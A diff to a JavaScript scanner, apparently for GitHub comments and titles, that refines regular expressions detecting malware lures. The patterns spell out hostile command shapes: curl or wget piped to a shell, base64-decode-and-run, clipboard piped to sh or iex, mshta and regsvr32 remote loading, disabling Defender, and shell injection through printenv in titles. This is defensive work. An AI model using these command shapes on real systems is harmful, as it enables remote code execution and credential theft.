-const CMD_THEN_RUN = /\b(?:curl|wget)(?:\.exe)?\b[^\n]{0,400}(?:&&?|;)\s{0,5}(?:start\s{1,5}(?:""\s{0,3})?)?["']?(?:explorer(?:\.exe)?\s{1,3}\/select,\S{1,200}\.(?:msi|exe|js|vbs|hta|bat|cmd|lnk)\b|(?:wscript|cscript|mshta|rundll32|regsvr32|msiexec|powershell)(?:\.exe)?\s|%\w{2,20}%\\|(?:\.\\)?[\w.-]{1,60}\.(?:exe|bat|cmd|vbs|js|hta|msi|ps1)\b)/i;
-const DECODE_RUN = new RegExp(`\\b(?:base64\\s{1,5}(?:-i?d\\w{0,2}|-D|--d\\w{0,5})|xxd\\s{1,5}-r|openssl\\s{1,5}(?:enc|base64)\\b[^\\n|]{0,80}-d)\\b[^\\n]{0,200}\\|\\s{0,5}${INTERPRETER}|\\b(?:ba|z)?sh\\b[^\\n]{0,20}(?:\\$|<)\\([^\\n]{0,4000}\\bbase64\\s{1,5}(?:-d|-D|--decode)`, 'i');
+const CMD_THEN_RUN = /\b(?:curl|wget)(?:\.exe)?\b[^\n]{0,400}(?:&&?|;)\s{0,5}(?:start\s{1,5}(?:""\s{0,3})?)?["']?(?:explorer(?:\.exe)?\s{1,3}\/select,\S{1,200}\.(?:msi|exe|js|vbs|hta|bat|cmd|lnk)\b|(?:wscript|cscript|mshta|rundll32|regsvr32|msiexec|powershell)(?:\.exe)?\s|%\w{2,20}%\\|(?:\.\\)?[\w.-]{1,100}\.(?:exe|bat|cmd|vbs|js|hta|msi|ps1)\b)/i;
+const DECODE_RUN = new RegExp(`\\b(?:base(?:64|32)\\s{1,5}(?:-i?d\\w{0,2}|-D|--d\\w{0,5})|xxd\\s{1,5}-r|openssl\\s{1,5}(?:enc|base64)\\b[^\\n|]{0,80}-d)\\b[^\\n]{0,200}\\|\\s{0,5}${INTERPRETER}|(?:^|[^\\w./-])${FOLDER}rev\\s{0,3}(?:<<<[^\\n]{0,4000}?)?\\|\\s{0,5}${INTERPRETER}|\\b(?:echo|printf)\\b[^\\n]{1,3000}\\|\\s{0,3}${FOLDER}tr\\s{1,3}["'\\\\]{0,5}\\[?[a-z\\d]{1,60}-[a-z][^\\n|]{3,80}\\|\\s{0,5}${INTERPRETER}|\\btr\\s{1,3}["'\\\\]{0,5}a-za-z["'\\\\]{0,5}\\s{1,3}["'\\\\]{0,5}n-za-mn-za-m["'\\\\]{0,5}\\s{0,3}\\|\\s{0,5}${INTERPRETER}|\\b(?:eval|source|osascript)\\b[^\\n]{0,20}(?:\\$|<)\\([^\\n]{0,60}?[a-z\\d+/]{16,4000}[^\\n]{0,40}\\b(?:base64\\s{1,5}(?:-d|-D|--decode)|openssl\\s[^\\n|)]{0,60}-d\\b|xxd\\s{1,5}-r)|\\b(?:ba|z)?sh\\b[^\\n]{0,20}(?:\\$|<)\\([^\\n]{0,4000}\\bbase64\\s{1,5}(?:-d|-D|--decode)`, 'i');
 // printf '\x63\x75...' | sh
-const BYTES_RUN = new RegExp(`\\b(?:printf|echo)\\b[^\\n|]{0,200}(?:\\\\x[\\da-f]{2}|\\\\0?[0-7]{3}){3}[^\\n|]{0,4000}\\|\\s{0,5}${INTERPRETER}`, 'i');
+const BYTES_RUN = new RegExp(`\\b(?:printf|echo)\\b[^\\n|]{0,200}(?:\\\\{1,4}x[\\da-f]{2}|\\\\{1,4}0?[0-7]{3}){3}[^\\n|]{0,4000}\\|\\s{0,5}${INTERPRETER}`, 'i');
 const PS_ENCODED = /\b(?:powershell|pwsh)(?:\.exe)?\b[^\n]{0,300}\s[-/]e(?:n(?:c(?:o\w{0,12})?)?|c)?\s{1,5}["']?[a-z0-9+/=]{24}/i;
 const FROM_BASE64 = /\bfrombase64string\b/i;
 const CHAR_CODES = /(?:\[char\]\s{0,3}\(?(?:0x)?[\da-f]{2,4}[^\n]{0,40}){3}|(?:\b\d{2,5}\s{0,2},\s{0,2}){8}[^\n]{0,80}\[char/i;
-const REMOTE = '(?:https?:|\\\\\\\\[\\w.-]{1,100}(?:@\\w{1,6}){0,2}\\\\)';
+// C:\\Program Files\\A\\B with doubled signs, as in JSON, is no remote folder
+const REMOTE = '(?:https?:|(?<![\\w)]|(?<!/)\\b[a-z]:)\\\\\\\\[\\w.-]{1,100}(?:@\\w{1,6}){0,2}\\\\)';
 const COVERT_TOOL = [
-  new RegExp(`\\bmshta(?:\\.exe)?["']?\\s{1,5}["']?(?:${REMOTE}|javascript:|vbscript:)`, 'i'),
+  new RegExp(`\\bmshta(?:\\.exe)?["']?\\s{1,5}["']?(?:${REMOTE}|(?:javascript|vbscript|about(?!:blank\\b)):)`, 'i'),
   new RegExp(`\\b(?:regsvr32|rundll32|wscript|cscript|regasm|installutil|cmstp|odbcconf)(?:\\.exe)?["']?(?=\\s)[^\\n[\\]\\x60]{0,200}${REMOTE}`, 'i'),
   /\bfinger(?:\.exe)?\s{1,5}[\w.-]{0,60}@[\w.-]{3,100}[^\n]{0,60}\|/i,
   /\bnslookup(?:\.exe)?\b[^\n]{0,200}\|[^\n]{0,200}\b(?:powershell|pwsh|cmd|iex)\b/i,
   /\b(?:net\s{1,3}use|pushd)\b[^\n]{0,60}\\\\[\w.-]{1,100}@(?:ssl|\d{2,5})\b[^\n]{0,300}&/i,
-  /\bconhost(?:\.exe)?\b[^\n]{0,40}--headless\b[^\n]{0,60}\b(?:powershell|pwsh|cmd|mshta|curl)\b[^\n]{0,200}\b(?:irm|iwr|invoke-|curl|https?:|-enc)/i,
+  /\bconhost(?:\.exe)?\b[^\n]{0,40}--headless\b[^\n]{0,60}\b(?:powershell|pwsh|cmd|mshta|curl)\b(?:[^\n]{0,200}\b(?:irm|iwr|invoke-|curl|https?:)|[^\n]{0,200}\s[-/]e(?:nc?\w{0,12}|c)?\s)/i,
   /\becho\b[^\n]{0,200}\bcreateobject\b[^\n]{0,400}(?:winhttp|xmlhttp|wscript\.shell)/i,
   /\b(?:search-ms|ms-(?:word|excel|powerpoint|msdt)):[^\s]{0,80}(?:https?:|\\\\)/i,
   /\bcurl\b[^\n|]{0,400}\|\s{0,5}(?:nohup\s{1,5})?osascript\b/i,
@@ -1637,21 +2279,30 @@ const COVERT_TOOL = [
   /\bpcalua(?:\.exe)?["']?\s{1,5}-a\s[^\n]{0,200}(?:\\\\|https?:|\b(?:mshta|powershell|pwsh|cmd|rundll32|wscript|cscript|msiexec)\b|%(?:public|temp|appdata|localappdata)%)/i,
   // a program from a remote folder, under a harmless name
   /\bpushd\s{1,3}["']?\\\\[\w.-]{3,100}\\[^\n&]{0,200}&{1,2}[^\n]{0,20}\b(?:rundll32|regsvr32|mshta|wscript|cscript)\b/i,
-  /[\w.-]{3,100}@ssl(?:@\d{1,5})?\\[^\s&|]{0,300}(?:["']?\s{0,3}&|\.(?:lnk|exe|hta|js|vbs|cmd|bat|dll)\b)/i,
+  /(?<=[\w.-]{3})@ssl(?:@\d{1,5})?\\[^\s&|]{0,300}(?:["']?\s{0,3}&|\.(?:lnk|exe|hta|js|vbs|cmd|bat|dll)\b)/i,
   /\bnet\s{1,3}use\s{1,3}[a-z*]:?\s{1,3}["']?https?:[^\n]{0,300}&\s{0,3}["']?[a-z]:\\/i,
   // a script that the page has left in the cache of the browser
   /\bfor\s{1,3}\/r\b[^\n]{0,300}\bcopy\b[^\n]{0,100}\.(?:bat|cmd|ps1|exe|js|vbs)\b[^\n]{0,60}&/i,
   /\b(?:powershell|pwsh)\b[^\n]{1,200}\b(?:get-clipboard\b[^\n]{0,200}\|\s{0,3}(?:iex|invoke-expression)\b|(?:iex|invoke-expression)[\s("$]{1,5}get-clipboard\b)/i,
-  /\bwindowsinstaller\.installer\b[^\n]{0,300}\binstallproduct\s{0,3}\(/i,
+  // the same without PowerShell in front, and on a Mac: pbpaste | sh, eval "$(pbpaste)"
+  /(?:^|[\s;&|"'({=])(?:gcb|get-clipboard)\b[^\n]{0,200}\|\s{0,3}(?:iex|invoke-expression)\b/i,
+  /(?:^|[\s;&|"'({`])(?:pbpaste|xclip|xsel|wl-paste)\b[^\n|;&]{0,60}\|\s{0,3}(?:sudo\s{1,3})?(?:\/[\w/]{1,20}\/)?(?:env\s{1,3})?(?:ba|z|da|k)?sh\b(?![^\S\n]{1,3}-n\b)/i,
+  /\b(?:eval|source|(?:ba|z|da|k)?sh\s{1,3}(?:-c|<<<))\s{1,3}["']?(?:\$\(|<\(|`)\s{0,3}(?:pbpaste|xclip|xsel|wl-paste)\b/i,
+  // the answer of a server as AppleScript
+  /\brun\s{1,3}script\b[^\n]{0,40}\bdo\s{1,3}shell\s{1,3}script\b[^\n]{0,20}\b(?:curl|wget)\b/i,
+  // the brackets around a plain text are gone by now, see unfold
+  /\bwindowsinstaller\.installer\b[^\n]{0,300}\binstallproduct\s{0,3}[("']/i,
   /\bapplescript:\/\/com\.apple\.scripteditor\S{0,60}[?&]script=/i,
 ];
 const SYSTEM_TOOL = [
   new RegExp(`\\b(?:msiexec|msbuild|forfiles|hh)(?:\\.exe)?(?=\\s)[^\\n[]{0,200}${REMOTE}`, 'i'),
   /\bcertutil(?:\.exe)?\b[^\n]{0,200}[-/](?:urlcache\b|verifyctl\b[^\n]{0,100}https?:)/i,
   /\bbitsadmin(?:\.exe)?\b[^\n]{0,200}\/transfer\b/i,
-  /\bcurl(?:\.exe)?\s(?=[^\n|]{0,300}[.:])[^\n|]{0,400}\|\s{0,5}cmd(?:\.exe)?(?![\w.-])/i,
+  /\bcurl(?:\.exe)?\s(?=[^\n|]{0,300}[.:])[^\n|]{0,400}\|\s{0,5}(?:(?:more|findstr|find|sort)\b[^\n|]{0,60}\|\s{0,5}){0,3}cmd(?:\.exe)?(?![\w.-])/i,
+  /\bcurl(?:\.exe)?\s(?=[^\n|]{0,300}[.:])[^\n|]{0,400}\|\s{0,5}\(?\s{0,3}(?:(?:cmd|start)(?:\.exe)?[^\n]{0,40}[\s"])?set\s{1,3}\/p\s{1,3}"?(\w{1,20})=[^\n]{0,80}[%!]\1[%!]/i,
   /\bfor\s{1,3}\/f\b[^\n]{0,80}?\bin\s{0,5}\(?\s{0,3}["'`]{0,2}\s{0,3}(?:curl|powershell|pwsh|mshta|certutil)\b(?=[^\n]{0,300}(?:https?:|\.\w))[^\n]{0,400}?[)"'`]\s{0,3}do\s{1,3}@?\(?\s{0,3}(?:(?:call|start|cmd(?:\.exe)?\s{1,3}\/\w)\s{1,3})?["']?%/i,
   /\bssh\b[^\n]{0,80}-o\s{0,3}["']?LocalCommand\b/i,
+  /\bssh(?:\.exe)?\s(?=[^\n|]{0,300}\w@\w)[^\n|]{0,300}\|\s{0,5}cmd(?:\.exe)?(?![\w.-])/i,
 ];
 const STEALTH = /-w(?:i(?:n(?:d\w{0,9})?)?)?\s{1,5}(?:h(?:id(?:den)?)?|1)\b|-e(?:xecutionpolicy|p|x|xec)\s{1,5}(?:bypass|unrestricted)\b|\bstart\s{1,3}(?:""\s{0,3})?\/min\b|\bnohup\b/i;
 const SECURITY_OFF = /\bset-mppreference\b[^\n]{0,80}-disable|\badd-mppreference\b[^\n]{0,80}-exclusion|\bspctl\b[^\n]{0,20}--(?:master|global)-disable|\bcsrutil\s{1,3}disable|\b(?:disable|turn\s{1,3}off|deactivate|pause)\s{1,3}(?:your\s{1,3}|the\s{1,3}|windows\s{1,3}|any\s{1,3})?(?:antivirus|anti-virus|windows\s{1,3}defender|defender|real-?time\s{1,3}protection|smart\s?screen|gatekeeper)\b/i;
@@ -1669,16 +2320,21 @@ const SAME_HERE = /\b(?:had|got|hit)\s{1,3}the\s{1,3}(?:exact\s{1,3})?same\b|\bs
 const URGENT = /\b(?:unusual|suspicious|unauthori[sz]ed)\s{1,3}(?:login|sign-?in|access|activity)|\b(?:update|patch|act)\s{1,3}immediately\b|\bcritical\s{1,3}(?:security\s{1,3})?(?:vulnerability|update|alert|exploit)\b|\b(?:severe|serious)\s{1,3}(?:security\s{1,3})?(?:vulnerability|exploit)\b|\b(?:immediate|urgent)\s{1,3}(?:security\s{1,3})?(?:update|action|patch)\s{1,3}(?:is\s{1,3})?(?:required|needed|necessary)\b|\bsecurity\s{1,3}(?:alert|vulnerability\s{1,3}detected)\b|\baccount\s{1,3}(?:will\s{1,3}be|has\s{1,3}been)\s{1,3}(?:suspended|locked|deleted|restricted|compromised)\b|\bgithub\s{1,3}(?:security|support|scanner)\s{0,3}(?:team|notice)?\b/i;
 const PATCHED = /\b(?:patched|fixed|repaired|hot-?fix(?:ed)?|cracked)\s{1,3}(?:[\w.-]{1,14}\s{1,3}){0,2}(?:builds?|version|release|binary|binaries|exe|dll|zip|archive|installer|package|client|copy|apk|jar)\b|\b(?:download|grab|get|install)\s{1,3}(?:[\w.-]{1,12}\s{1,3}){0,2}(?:patch(?:ed)?|fix(?:ed)?|hot-?fix)\b/i;
 const PASSWORD = /(?:^|[^\p{L}\w-])(?:password|passcode|pass|pwd|pw)\s{0,3}(?:is\s|:|-\s|：)[\s*_`]{0,4}(?![!$<{(*[]|(['"])\1(?!\w))\S/imu;
+const EVERY_PASSWORD = new RegExp(PASSWORD, 'gimu');
 // "password for the zip is x" and "password → x". A "password=x" is mostly somebody's settings.
 const PASSWORD_BARE = /(?:^|[\s(*_`])(?:password|passcode|pass|pwd|pw)(?:\s{1,3}(?:for|of|to)\s{1,3}(?:\w{1,12}\s{1,3}){0,2}(?:archive|zip|rar|7z|files?|folder|download|it)\s{0,3}(?:is\s|:)|\s{0,3}(?:→|[-=]>))\s{0,3}(?![=!$<{(*[]|(['"])\1(?!\w))\S/im;
+const EVERY_BARE = new RegExp(PASSWORD_BARE, 'gim');
 // "password: required" is an error message
-const NO_PASSWORD = /(?:\bis|\bmust|[:：=-]|\best|\bist|\bes|\bjest|\bé|\blà|是|は|는|은)\s{0,3}["'“«*_`]{0,3}\s{0,2}(?:(?:be|required|missing|invalid|incorrect|wrong|empty|blank|null|none|undefined|too|not|expired|changed|must|cannot|should|visible|hidden|shown|displayed|masked|saved|stored|sent|logged|printed|leaked|exposed|entered|typed|accepted|rejected|refused|checked|verified|encrypted|hashed|salted|reset|requested|needed|optional|correct|valid|hard-?coded|longer|shorter|in|sent|being|always|never|still|the|a|field|shows|visible|sichtbar|im)(?![\p{L}\d_])|visible|erforderlich|requis|obligator|obrigat|obbligator|wymagan|обязател|обов|bắt buộc|wajib|gerekli|zorunlu|必填|必须|必須|필수|مطلوب|आवश्यक|अनिवार्य)/giu;
+const NO_PASSWORD = /(?:\bis|\bmust|[:：=]|(?<!\b(?:log|sign))-|\best|\bist|\bes|\bjest|\bé|\blà|是|は|는|은)\s{0,3}["'“«*_`]{0,3}\s{0,2}(?:(?:be|required|missing|invalid|incorrect|wrong|empty|blank|null|none|undefined|too|not|expired|changed|must|cannot|should|visible|hidden|shown|displayed|masked|saved|stored|sent|logged|printed|leaked|exposed|entered|typed|accepted|rejected|refused|checked|verified|encrypted|hashed|salted|reset|requested|needed|optional|correct|valid|hard-?coded|longer|shorter|in|sent|being|always|never|still|the|a|field|shows|visible|sichtbar|im)(?![\p{L}\d_])|visible|erforderlich|requis|obligator|obrigat|obbligator|wymagan|обязател|обов|bắt buộc|wajib|gerekli|zorunlu|必填|必须|必須|필수|مطلوب|आवश्यक|अनिवार्य)/giu;
 // "PASS: Lint check." is a test result, when there are more lines like it
 const TEST_LINE = /^[ \t]{0,8}(?:[-*]\s{1,3})?(?:PASS|FAIL)(?:ED)?:\s/gm;
 const PASSED = /^([ \t]{0,8}(?:[-*]\s{1,3})?)PASS(?:ED)?:(?=\s{1,3}[A-Za-z-]{2,20}\s)|\bpass(?:ed)?:(?=\s{0,3}\d{1,6}\s{0,3}[|,;/]\s{0,3}fail)/gim;
 // a password for a test account is no password for an archive
 const LOGIN = /\b(?:log-?ins?|sign-?in|user(?:name)?|e-?mail|admin|(?:test|demo)\s{1,3}(?:account|user)|usuari[oa]|usuário|utilisateur|benutzer\p{L}{0,8}|utente|kullanıcı\p{L}{0,5}|giriş|użytkownik\p{L}{0,3}|akun)(?![\p{L}\d])|логин|логін|пользовател|користувач|用户|用戶|账[号户]|帳[號戶]|登[录錄入]|ユーザー|ログイン|アカウント|계정|사용자|로그인|아이디|المستخدم|यूज़र|यूजर|tài khoản/iu;
 // "here is a disk image, authenticate with the password x"
+// a sentence about the part of a program that lets people in, not about an account
+const LOGIN_TALK = /\b(?:log|sign)[- ]?in\s{1,3}(?:form|page|screen|button|bug|issue|error|problem|flow)\b[^\n.!?,;:\u0001]{0,60}[.!?,;]\s/gi;
+const LOGIN_TROUBLE = /\b(?:bugs?|issues?|errors?|problems?|(?:is|was|are|were)(?!\s{1,3}(?:(?:at|on|in|here|under|behind|below|above|live|online|public)\b|\/))|does|did|do|has|had|isn|wasn|doesn|didn|won|can|cannot|keeps?|stays?|never|still|not|no|broke\w{0,2}|fail\w{0,3}|crash\w{0,3}|freez\w{1,3}|hangs?|stopped|loops?)\b/i; // or it says where to log in
 const LOGIN_WITH = /\b(?:authenticate|log\s?in|sign\s?in)\s{1,3}(?:with|using)\s{1,3}(?:the\s{1,3})?(?:password|passcode)\b/i;
 const ARCHIVE = /\.(?:zip|rar|7z|exe|msi|iso|dmg|jar|apk)\b/i;
 const FIX_ARCHIVE = /(?:^|[^a-z])(?:hot)?(?:fix|patch|update|repair|solution|solved|workaround)(?:e[ds]|er)?(?:[^a-z][^/]{0,80})?\.(?:zip|rar|7z|exe|msi|apk)$/i;
@@ -1700,19 +2356,21 @@ const AIMED = new RegExp([
 ].join('|'), 'im');
 // "it is not a virus", "Defender calls it a trojan, that is a false positive"
 const REASSURED = new RegExp(`\\bfalse\\s{1,3}(?:positive|alarm)|\\b(?:not|no|isn['’]?t|without|zero|free\\s{1,3}of)\\s{1,3}(?:\\w{1,10}\\s{1,3}){0,2}${BAD}\\b`, 'i');
+const REASSURING = new RegExp(REASSURED, 'gi');
 // "this command removes the malware" sells a command, it does not warn about it
 const CLEANUP = new RegExp(`\\b(?:remov|clean|delet|stop|block|prevent|fix|kill|scan|eliminat)\\w{0,4}\\s{1,3}(?:\\w{1,12}\\s{1,3}){0,4}${BAD}\\b|\\b(?:log|console|error|warning)\\s{1,3}spam\\b`, 'gi');
 // "is this legit?", "looks like an attack", "now my sessions are gone"
-const DOUBT = /\b(?:is|are|was)\s{1,3}(?:this|that|it|these|the\s{1,3}(?:\w{1,12}\s{1,3}){1,2}?)\s{0,3}(?:\w{1,12}\s{1,3}){0,2}(?:legit\w{0,6}|safe|malware|malicious|scam|virus|trustworthy)\b[^.!\n]{0,60}\?|^\W{0,5}(?:legit|safe|scam|malware)\s?\?|\blooks?\s{1,3}like\s{1,3}(?:an?\s{1,3})?(?:attack|malware|scam|phishing)\b|\bi(?:['’]ve)?\s{1,3}(?:have\s{1,3})?reported\s{1,3}(?:this|that|the|both)\s{1,3}(?:user|account|comment|reply|post|spam|scam|malware)\b|\b(?:got|been|was|were)\s{1,3}(?:hacked|compromised|infected)\b|\bsessions?\s{1,3}(?:are|were|got)\s{1,3}(?:gone|stolen|hijacked)\b/im;
+const DOUBT = /\b(?:is|are|was)\s{1,3}(?:this|that|it|these|the\s{1,3}(?:\w{1,12}\s{1,3}){1,2}?)\s{0,3}(?:(?:\w{1,12}|100\s?%)\s{1,3}){0,2}(?:legit\w{0,6}|safe|malware|malicious|scam|virus|trustworthy)\b[^.!\n]{0,60}\?|^\W{0,5}(?:legit|safe|scam|malware)\s?\?|\blooks?\s{1,3}like\s{1,3}(?:an?\s{1,3})?(?:attack|malware|scam|phishing)\b|\bi(?:['’]ve)?\s{1,3}(?:have\s{1,3})?reported\s{1,3}(?:this|that|these|those|the|both|all)\s{1,3}(?:users?|accounts?|comments?|repl(?:y|ies)|posts?|spam|scams?|malware)\b|\b(?:got|been|was|were)\s{1,3}(?:hacked|compromised|infected)\b|\bsessions?\s{1,3}(?:are|were|got)\s{1,3}(?:gone|stolen|hijacked)\b/im;
 // "Is this safe? Sure" and "worked for me, is it legit?" are the seller talking
 const SELF_SOLD = /\?\s{0,3}(?:yes|yep|yeah|sure|of\s{1,3}course|i\s{1,3}(?:think\s{1,3}so|checked|reviewed)|it\s{1,3}(?:is|was)|works?|for\s{1,3}me|no\s{1,3}problems?|sí|sim|oui|ja|tak|evet|да|はい|네|安全)(?![\p{L}])|\b(?:fixed|solved|sorted|worked|works|did\s{1,3}the\s{1,3}trick)\b[^.\n]{0,20}\bfor\s{1,3}me\b(?![^\n]{0,60}\b(?:but|until|then|now)\b)/iu;
-const ASSURED = /\b(?:yes|yep|yeah|totally|perfectly|completely|100\s?%)\b[^\n]{0,20}\b(?:safe|legit|clean|official)\b|\b(?:it|this|that)(?:['’]s|\s{1,3}is)\s{1,3}(?:\w{1,10}\s{1,3})?(?:safe|legit|clean|official|real|not\s{1,3}(?:an?\s{1,3})?(?:scam|malware|virus|attack))\b(?![^\n]{0,60}\?)/i;
+// but "is this completely safe?" still asks
+const ASSURED = /(?:\b(?:yes|yep|yeah|totally|perfectly|completely)\b|\b100\s?%)[^\n]{0,20}\b(?:safe|legit|clean|official)\b(?![^\n.!]{0,60}\?)|\b(?:it|this|that)(?:['’]s|\s{1,3}is)\s{1,3}(?:\w{1,10}\s{1,3})?(?:safe|legit|clean|official|real|not\s{1,3}(?:an?\s{1,3})?(?:scam|malware|virus|attack))\b(?![^\n]{0,60}\?)/i;
 // replies sent by mail drag the whole thread along
 const MAIL_REPLY = /(?<!-)-{2,}\s{0,3}(?:replied|original|forwarded)\s{1,3}message\s{0,3}-{2,}|\*{3}@\*{3}\.\*{3}|^On\s[^\n]{5,200}\bwrote:\s*$/im;
 
 // English is above, the other languages are in languages.js
 // "this never fixed it for me", "nobody has solved it" and "not sure this fixes it" claim nothing
-const NO_FIX_CLAIM = new RegExp('(?:(?:\\b(?:not|cannot|no\\s{1,3}longer|never|nothing|nobody|no\\s{1,3}one|hardly|barely|partly|partially|sometimes|(?:none\\s{1,3}of|not\\s{1,3}even|nothing\\s{1,3}(?:in|on|from|of|here|above|below|about))(?:\\s{1,3}(?!(?:but|until|except|unless|then|so)\\b)\\w{1,15}){0,5}|no\\s{1,3}(?:version|solution|fix|answer|command|script|suggestion|workaround|update|comment|advice|tip|method|option|patch|amount)(?:\\s{1,3}(?!(?:but|until|except|unless|then|so|this|that|it)\\b)\\w{1,15}){0,5}|(?:none|neither|not\\s{1,3}(?:a\\s{1,3}single\\s{1,3})?one)(?:\\s{1,3}of\\s{1,3}(?:this|that|these|those|them|it))?|neither\\s{1,3}\\w{1,12}|neither(?:\\s{1,3}[\\w.-]{0,19}\\w){1,3}?\\s{1,3}nor(?:\\s{1,3}(?!(?:but|until|except|unless|then|so|this|that|it)\\b)[\\w.-]{0,19}\\w){1,3}|nothing\\s{1,3}(?:i|we)(?:[\'’]ve)?(?:\\s{1,3}\\w{1,12}){1,3})|n[\'’]t)'
+const NO_FIX_CLAIM = new RegExp('(?:(?:\\b(?:not|cannot|no\\s{1,3}longer|never|nothing|nobody|no\\s{1,3}one|hardly|barely|partly|partially|sometimes|(?:none\\s{1,3}of|not\\s{1,3}even|nothing\\s{1,3}(?:in|on|from|of|here|above|below|about))(?:\\s{1,3}(?!(?:but|until|except|unless|then|so)\\b)\\w{1,15}){0,5}|no\\s{1,3}(?:version|solution|fix|answer|command|script|suggestion|workaround|update|comment|advice|tip|method|option|patch|amount)(?:\\s{1,3}(?!(?:but|until|except|unless|then|so|this|that|it)\\b)\\w{1,15}){0,5}|(?:none|neither|not\\s{1,3}(?:a\\s{1,3}single\\s{1,3})?one)(?:\\s{1,3}of\\s{1,3}(?:this|that|these|those|them|it))?|neither\\s{1,3}\\w{1,12}|neither(?:\\s{1,3}[\\w.-]{0,19}\\w){1,3}?\\s{1,3}nor(?:\\s{1,3}(?:this|that|it)\\b|(?:\\s{1,3}(?!(?:but|until|except|unless|then|so|this|that|it)\\b)[\\w.-]{0,19}\\w){1,3})|nothing\\s{1,3}(?:i|we)(?:[\'’]ve)?(?:\\s{1,3}\\w{1,12}){1,3})|n[\'’]t)'
   + '|\\b(?:not\\s{1,3}sure|unsure|unclear|wonder|doubt|can(?:not|[\'’]t)\\s{1,3}say|don[\'’]t\\s{1,3}(?:think|believe))\\s{1,3}(?:(?:if|that|whether)\\s{1,3})?(?:this|that|it))\\s{1,3}'
   + '(?:(?:have|has|had|been|be|really|actually|yet|fully|completely|even|ever|seem|appear|to)\\s{1,3}){0,3}(?:fix(?:ed|es)?|solve[ds]?|resolve[ds]?|cleared|sorted|work(?:s|ed)?)\\b', 'gi');
 // a sentence ends at an empty line, and at a line break when the next line starts with a capital
@@ -1720,18 +2378,35 @@ const claimsInEnglish = (t) => FIX_CLAIM.test(t) && t.split(/\n[^\S\n]*(?:\n|(?=
   const said = part.replace(NO_FIX_CLAIM, ' - ');
   return [...said.matchAll(new RegExp(FIX_CLAIM, 'gi'))].some((m) => !isAsked(said.slice(m.index + m[0].length, m.index + m[0].length + 80)));
 });
-const claimsFix = (t) => claimsInEnglish(t) || says('fix', t);
+/** Asks about the text as it was written, and about the one that the page shows. The last few stay in memory, since several rules ask the same. */
+const remembered = (make) => {
+  const pages = new Map();
+  return (t) => {
+    let page = pages.get(t);
+    if (page === undefined) {
+      if (pages.size > 7) pages.clear();
+      pages.set(t, page = make(t));
+    }
+    return page;
+  };
+};
+const onPage = remembered(asShown), seen = remembered(inSight);
+const eitherWay = (ask) => (t) => ask(t) || (onPage(t) !== t && ask(onPage(t)));
+/** For what makes rsGuard hold back: only the words that the page shows count. */
+const asOnPage = (ask) => (t) => ask(onPage(t));
+const claimsFix = eitherWay((t) => claimsInEnglish(t) || says('fix', t));
 // "same error here" is how honest bug reports start as well
-const sameHere = (t) => SAME_HERE.test(t) || says('same', t);
-const asksToRun = (t) => RUN_REQUEST.test(t) || says('run', t);
-const asksToPaste = (t) => PASTE_RUN.test(t) || says('paste', t);
+const sameHere = eitherWay((t) => SAME_HERE.test(t) || says('same', t));
+const asksToRun = eitherWay((t) => RUN_REQUEST.test(t) || says('run', t));
+const asksToPaste = eitherWay((t) => PASTE_RUN.test(t) || says('paste', t));
 const sellsIt = (t) => claimsFix(t) || sameHere(t) || asksToRun(t) || asksToPaste(t) || PATCHED.test(t) || says('patched', t);
 const sellsInEnglish = (t) => [FIX_CLAIM, SAME_HERE, RUN_REQUEST, PASTE_RUN, PATCHED].some((re) => re.test(t));
-const warns = (t) => CAUTION.test(t) || says('warn', t);
+// "virus" is a word of other languages too, and "not a virus" is no warning in any of them
+const warns = asOnPage((t) => CAUTION.test(t) || says('warn', t.replace(REASSURING, ' ')));
 // a warning about the command itself, and not "this is not a virus". One foreign
 // word below an English lure warns nobody.
-const warnsOfThis = (t) => !REASSURED.test(t) && !says('harmless', t) && (AIMED.test(t.replace(CLEANUP, ' ')) || (says('warn', t) && !sellsInEnglish(t)));
-const doubts = (t) => (DOUBT.test(t) && !ASSURED.test(t)) || (says('doubt', t) && !sellsInEnglish(t));
+const warnsOfThis = asOnPage((t) => !REASSURED.test(t) && !says('harmless', t) && (AIMED.test(t.replace(CLEANUP, ' ')) || (says('warn', t) && !sellsInEnglish(t))));
+const doubts = asOnPage((t) => (DOUBT.test(t) && !ASSURED.test(t)) || (says('doubt', t) && !sellsInEnglish(t)));
 
 // shell code in a title or a branch name is meant for a workflow that pastes it into a script
 const TITLE_CODE = /\$\{IFS\}|\$\(\s{0,3}(?:env\s{0,3}[|)]|printenv|curl\s|wget\s|(?:ba)?sh\s{1,3}-c|cat\s{1,3}[~/$]|whoami|nc\s|python3?\s{1,3}-c|gh\s{1,3}auth|base64\s|\{\s{0,3}(?:curl|wget),)|["'`;]\s{0,3}(?:;|&&|\|\|?)\s{0,3}(?:(?:curl|wget)\s{1,3}(?:-|\$|[\"']?https?:|[\w-]{1,60}\.\w)|(?:ba)?sh\s{1,3}(?:-c|<)|python3?\s{1,3}(?:-c|<)|env\s{0,3}\||printenv\b|cat\s{1,3}\/|nc\s)|`\s{0,3}(?:curl|wget)\s[^`]{0,200}\|\s{0,3}(?:ba)?sh\s{0,3}`/i;
@@ -1754,7 +2429,7 @@ const ACCOUNT_PAGE = /\bgithub\b.{0,40}\b(?:support|security|settings|password|2
 const FROM_GITHUB = /\byour\s{1,3}github\s{1,3}(?:account|password|profile)\b|\bgithub\s{1,3}(?:security|support|account)\b/i;
 const REAL_GITHUB = ['github.com', 'github.blog', 'githubstatus.com', 'githubapp.com', 'githubcopilot.com']; // anybody can have a page on github.io
 // surveys about GitHub, and its bug bounty
-const NO_COPY = /^(?:hackerone\.com|forms\.gle|docs\.google\.com|forms\.office\.com|\w{1,40}\.typeform\.com)$/;
+const NO_COPY = /^(?:hackerone\.com|forms\.gle|docs\.google\.com|forms\.office\.com|[\w-]{1,40}\.typeform\.com)$/;
 const PICKED = /\b(?:you|your\s{1,3}(?:github\s{1,3})?(?:account|profile|wallet))\s{0,3}(?:have\s{1,3}been|has\s{1,3}been|were|was|are|is|'ve\s{1,3}been|'re)\s{1,3}(?:\w{1,12}\s{1,3}){0,2}(?:selected|chosen|eligible|qualified|allocated|awarded|rewarded)\b|\bcongratulations\b|\byou(?:'ve|\s{1,3}have)?\s{1,3}won\b(?!['’]t)|\b(?:selected|chosen|chose|picked)\s{1,3}(?:you|(?:\w{1,12}\s{1,3})?(?:developers|contributors))\b/i;
